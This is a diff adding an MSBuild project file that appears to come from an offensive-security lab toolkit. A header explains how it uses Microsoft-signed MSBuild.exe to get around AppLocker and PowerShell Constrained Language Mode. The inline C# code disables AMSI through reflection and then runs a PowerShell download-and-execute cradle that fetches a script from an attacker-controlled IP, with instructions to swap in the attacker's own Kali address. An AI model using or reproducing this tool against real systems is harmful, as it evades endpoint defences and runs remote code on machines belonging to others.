@@ -1,0 +1,71 @@
+<!--
+╔══════════════════════════════════════════════════════════════════════════════╗
+║     CLM BYPASS — MSBuild Version (AppLocker Bypass)                          ║
+╠══════════════════════════════════════════════════════════════════════════════╣
+║  Use when AppLocker blocks .exe AND InstallUtil doesn't work                 ║
+║                                                                              ║
+║  EXECUTE (no compilation needed — MSBuild compiles inline!):                 ║
+║    C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe ^             ║
+║      clm_bypass.csproj                                                       ║
+║                                                                              ║
+║  CHANGE: Replace 192.168.45.208 with your Kali IP                           ║
+║                                                                              ║
+║  WHY THIS WORKS:                                                             ║
+║    - MSBuild.exe is Microsoft-signed → AppLocker allows it                   ║
+║    - MSBuild supports inline C# via CodeTaskFactory                          ║
+║    - The C# code creates a FullLanguage runspace → bypasses CLM              ║
+║    - No .exe or .dll file needs to be on disk (MSBuild compiles in memory)   ║
+╚══════════════════════════════════════════════════════════════════════════════╝
+-->
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Build">
+    <CLMBypassTask />
+  </Target>
+  <UsingTask TaskName="CLMBypassTask" TaskFactory="CodeTaskFactory"
+    AssemblyFile="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Reference Include="System.Management.Automation" />
+      <Code Type="Class" Language="cs">
+<![CDATA[
+using System;
+using System.Management.Automation;
+using System.Management.Automation.Runspaces;
+using Microsoft.Build.Framework;
+using Microsoft.Build.Utilities;
+
+public class CLMBypassTask : Task
+{
+    public override bool Execute()
+    {
+        // Create FullLanguage runspace (bypasses CLM)
+        Runspace rs = RunspaceFactory.CreateRunspace();
+        rs.Open();
+        
+        // AMSI bypass
+        PowerShell amsiPS = PowerShell.Create();
+        amsiPS.Runspace = rs;
+        amsiPS.AddScript(@"
+            $t=[Ref].Assembly.GetTypes()|%{if($_.Name -like '*iUtils'){$_}}
+            $f=$t.GetFields('NonPublic,Static')|?{$_.Name -like '*Context'}
+            $f.SetValue($null,[IntPtr]::Zero)
+        ");
+        amsiPS.Invoke();
+        amsiPS.Dispose();
+        
+        // Download and execute cradle
+        // CHANGE THIS IP to your Kali:
+        PowerShell ps = PowerShell.Create();
+        ps.Runspace = rs;
+        ps.AddScript("IEX(New-Object Net.WebClient).DownloadString('http://192.168.45.208/ps_runner_cradle.ps1')");
+        ps.Invoke();
+        ps.Dispose();
+        
+        rs.Close();
+        return true;
+    }
+}
+]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
